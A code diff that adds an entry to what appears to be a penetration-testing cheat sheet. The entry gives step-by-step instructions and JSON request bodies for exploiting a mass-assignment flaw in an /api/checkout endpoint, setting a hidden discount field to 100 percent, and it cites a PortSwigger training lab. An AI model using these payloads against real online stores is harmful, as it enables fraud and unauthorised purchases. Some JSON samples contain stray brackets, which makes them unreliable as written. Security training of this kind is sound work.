@@ -207,6 +207,47 @@ verifies the signature successfully, and treats the request as administrator.
 
 ##### END EXPLOITATION`
             },
+            {
+                title: "MASS ASSIGNMENT: abuse /api endpoint",
+                explanation: "By exploiting a mass assignment vulnerability in the /api endpoint, an attacker can manipulate the request payload to escalate privileges or bypass authorization checks, such as applying a 100% discount to a purchase.",
+                language: markdown,
+                command: "MASS ASSIGNMENT: abuse /api/checkout endpoint",
+                command_variation: `##### REQUIREMENTS:
+- crawl the host and manually click through all the flows
+
+##### REFERENCE:
+https://portswigger.net/web-security/api-testing/lab-exploiting-mass-assignment-vulnerability
+
+##### DESCRIPTION:
+By exploiting a mass assignment vulnerability in the /api endpoint, an attacker can manipulate the request payload to escalate privileges or bypass authorization checks, such as applying a 100% discount to a purchase.
+
+##### START EXPLOITATION
+ 
+# 1. Crawl the host
+Run a crawler audit to map all endpoints. Also manually click through the happy flows, note the \`/api\` endpoint, then start the crawler.
+
+# 2. Inspect the GET call to \`/api/checkout\` (chosen-discount)
+\`\`\`json
+{
+  "chosen-discount": { "percentage": 0 },
+  "chosen-products": [ {  } ]]
+}
+\`\`\`
+# 3. Inspect the POST call to \`/api/checkout\` (only value is \`chosen-products\`, no \`chosen-discount\`))
+\`\`\`json
+{
+  "chosen-products": [ { "product-id": "1", "quantity": 470 } ]]
+}
+\`\`\`
+# 4. edit the JSON body, set chosen-discount to 100, the request succeeds and you "purchase" the product
+\`\`\`json
+{
+  "chosen-discount": { "percentage": 100 },
+  "chosen-products": [ { "product-id": "1", "quantity": 470 } ]
+}
+\`\`\`
+##### END EXPLOITATION`
+            },
         ]
     },
     {
